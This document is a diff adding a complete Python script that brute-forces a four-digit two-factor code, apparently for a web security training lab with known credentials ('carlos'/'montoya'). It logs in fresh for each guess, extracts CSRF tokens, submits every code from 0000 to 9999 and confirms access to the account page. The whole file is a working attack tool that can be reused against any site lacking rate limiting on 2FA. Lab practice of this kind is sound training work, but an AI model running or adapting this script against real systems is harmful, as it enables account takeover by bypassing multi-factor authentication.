@@ -1,0 +1,65 @@
+import re
+import time
+import requests
+
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+login_url = f"{base_url}/login"
+mfa_url = f"{base_url}/login2"
+USER, PASS = "carlos", "montoya"
+
+
+def get_csrf(html):
+    match = re.search(r'name="csrf"[^>]*value="([^"]+)"', html) or \
+            re.search(r'value="([^"]+)"[^>]*name="csrf"', html)
+    return match.group(1) if match else None
+
+
+def try_code(code, attempts=3):
+    """Log in as carlos in a fresh session, then submit one 2FA guess. Returns True on success."""
+    for attempt in range(1, attempts + 1):
+        try:
+            s = requests.Session()
+
+           
+            page = s.get(login_url, timeout=30)
+            data = {'username': USER, 'password': PASS}
+            token = get_csrf(page.text)
+            if token:
+                data['csrf'] = token
+            login = s.post(login_url, data=data, allow_redirects=False, timeout=30)
+            if "login2" not in login.headers.get("Location", ""):
+                return False  # login did not reach the 2FA step
+
+            mfa_page = s.get(mfa_url, timeout=30)
+            data2 = {'mfa-code': code}
+            token2 = get_csrf(mfa_page.text)
+            if token2:
+                data2['csrf'] = token2
+            r = s.post(mfa_url, data=data2, allow_redirects=False, timeout=30)
+            if r.status_code == 302 and "/my-account" in r.headers.get("Location", ""):
+                # Confirm the session is carlos before reporting success
+                account = s.get(f"{base_url}/my-account", timeout=30)
+                return USER in account.text
+            return False
+        except requests.RequestException as e:
+            if attempt == attempts:
+                print(f"[*] Code {code} failed after {attempts} tries: {type(e).__name__}")
+                return False
+            time.sleep(2)
+    return False
+
+
+found = None
+for n in range(10000):
+    code = f"{n:04d}"
+    if try_code(code):
+        found = code
+        print(f"[*] Valid 2FA code for {USER}: {code}")
+        break
+    if n % 100 == 0:
+        print(f"[*] Tried up to {code}...")
+
+if found is None:
+    print("[*] No code matched. The code may have reset mid-run, so run the script again.")
+else:
+    print("[*] Check the lab banner to confirm it is solved.")
